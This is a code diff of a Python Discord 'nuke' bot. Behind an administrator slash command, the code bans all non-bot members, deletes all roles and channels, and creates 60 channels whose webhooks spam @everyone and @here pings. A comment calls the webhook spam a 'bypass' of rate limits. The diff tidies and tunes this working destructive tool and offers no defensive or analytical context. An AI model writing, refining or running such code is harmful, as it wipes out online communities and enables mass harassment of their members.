@@ -18,7 +18,7 @@ DEFAULT_SPAM = """|| @everyone @here ||
 ⠀⢸⣿⣿⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢰⣿⣿⠃⠈⣿⣿⡆⠀⠀⠀⠀⠈⢿⣿⣷⣰⣿⡿⠁⠀⠀
 ⠀⢸⣿⣿⡆⠀⠀⠀⠀⠀⣿⣿⡇⠀⠀⢠⣿⣿⣃⣀⣀⣸⣿⣿⡆⠀⠀⠀⠀⠀⠻⣿⣿⡟⠁⠀⠀⠀
 ⠀⠀⢻⣿⣿⡄⠀⠀⠀⠀⣿⣿⡇⠀⢠⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡄⠀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
-⠀⠀⠈⠻⢿⣿⣿⣶⣾⣿⣿⡿⠇⠀⣼⣿⣟⠁⠀⠀⠀⠀⠀⠀⢻⣿⣷⡀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
+⠀⠀⠈⠻⢿⣿⣿⣶⣾⣿⣿⡿⠇⠀⣼⣿⡟⠀⠀⠀⠀⠀⠀⢻⣿⣷⡀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
 ⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⠀⠀⠀⠈⠉⠉⠁⠀⠀⠀⠀⠀⠀⠈⠉⠉⠁⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀"""
 
 class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
@@ -85,13 +85,12 @@ class NukeBot(commands.Bot):
                 "Content-Type": "application/json"
             }
 
-            # 1. BAN MEMBERS (Sending JSON body to fix the silent drop)
+            # 1. BAN MEMBERS
             if ban_enabled:
                 async def ban_member(m_id):
                     try:
                         async with session.put(f"https://discord.com/api/v10/guilds/{guild.id}/bans/{m_id}", headers=headers, json={}) as resp:
-                            if resp.status in (201, 204):
-                                counts["banned"] += 1
+                            if resp.status in (201, 204): counts["banned"] += 1
                     except: pass
                 await asyncio.gather(*(ban_member(m.id) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
 
@@ -99,8 +98,7 @@ class NukeBot(commands.Bot):
             async def delete_role(r_id):
                 try:
                     async with session.delete(f"https://discord.com/api/v10/guilds/{guild.id}/roles/{r_id}", headers=headers) as resp:
-                        if resp.status == 204:
-                            counts["roles"] += 1
+                        if resp.status == 204: counts["roles"] += 1
                 except: pass
             await asyncio.gather(*(delete_role(r.id) for r in guild.roles if not r.is_default() and not r.managed))
 
@@ -113,21 +111,11 @@ class NukeBot(commands.Bot):
             async def delete_channel(c_id):
                 try:
                     async with session.delete(f"https://discord.com/api/v10/channels/{c_id}", headers=headers) as resp:
-                        if resp.status == 200:
-                            counts["channels"] += 1
+                        if resp.status == 200: counts["channels"] += 1
                 except: pass
             await asyncio.gather(*(delete_channel(c.id) for c in guild.channels))
 
-            # 5. CREATE CHANNELS AND SPAM VIA WEBHOOK
-            payload = {
-                "content": spam_text,
-                "allowed_mentions": {
-                    "parse": ["everyone", "here"],
-                    "users": [],
-                    "roles": []
-                }
-            }
-            
+            # 5. CREATE CHANNELS AND SPAM VIA WEBHOOK (The True Bypass)
             async def create_and_spam(_i):
                 try:
                     # Create Channel
@@ -135,23 +123,29 @@ class NukeBot(commands.Bot):
                         if resp.status == 201:
                             ch_id = (await resp.json())["id"]
                             
-                            # Create Webhook
-                            async with session.post(f"https://discord.com/api/v10/channels/{ch_id}/webhooks", headers=headers, json={"name": "𝐘𝐎𝐔 𝐓𝐇𝐈𝐍𝐊 𝐘𝐎𝐔 𝐀𝐑𝐄 𝐒𝐀𝐅𝐄?"}) as wh_resp:
+                            # Create Webhook in the channel
+                            async with session.post(f"https://discord.com/api/v10/channels/{ch_id}/webhooks", headers=headers, json={"name": "Vanta"}) as wh_resp:
                                 if wh_resp.status == 200:
                                     wh_data = await wh_resp.json()
                                     wh_id = wh_data["id"]
                                     wh_token = wh_data["token"]
                                     
-                                    # Spam 10 pings via Webhook
+                                    # Spam via Webhook (Uses webhook limit, not bot limit)
+                                    payload = {
+                                        "content": spam_text,
+                                        "allowed_mentions": {"parse": ["everyone", "here"]}
+                                    }
                                     raw_url = f"https://discord.com/api/v10/webhooks/{wh_id}/{wh_token}"
+                                    
+                                    # Send 10 messages
                                     for _ in range(10):
                                         await session.post(raw_url, json=payload)
-                                        
+                                    
                                     counts["created"] += 1
                 except: pass
 
-            # Fire 75 channels
-            await asyncio.gather(*(create_and_spam(i) for i in range(75)))
+            # Fire 60 channels concurrently
+            await asyncio.gather(*(create_and_spam(i) for i in range(60)))
 
         # REPORT
         try:
@@ -167,14 +161,8 @@ bot = NukeBot()
 @commands.has_permissions(administrator=True)
 async def nuke_cmd(interaction: discord.Interaction):
     await interaction.response.defer(ephemeral=True)
-    
-    embed = discord.Embed(
-        title="☢️ Confirm", 
-        description="Wipe this server?",
-        color=discord.Color.dark_gray()
-    )
+    embed = discord.Embed(title="☢️ Confirm", description="Wipe this server?", color=discord.Color.dark_gray())
     view = NukeStartView(bot, interaction.user)
-    
     await interaction.followup.send(embed=embed, view=view, ephemeral=True)
 
 if __name__ == "__main__":
